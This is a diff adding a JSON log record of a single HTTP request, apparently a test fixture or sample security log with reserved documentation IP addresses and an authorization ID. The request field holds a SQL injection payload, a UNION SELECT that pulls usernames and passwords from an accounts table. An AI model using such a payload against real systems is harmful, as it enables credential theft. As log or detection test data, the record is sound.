@@ -1,0 +1,15 @@
+[
+  {
+    "action": "http_request",
+    "authorization_id": "AUTH-52d2d76886d8",
+    "destination_ip": "203.0.113.9",
+    "method": "GET",
+    "path": "/resource/fb95cb8619cb",
+    "request": "GET /resource/fb95cb8619cb?id=1 UNION SELECT username,password FROM accounts",
+    "response_status": 200,
+    "source_ip": "192.0.2.12",
+    "submitted_fields": [],
+    "timestamp": "2026-09-03T09:02:00Z",
+    "user_id": "member_4b96672a270a"
+  }
+]
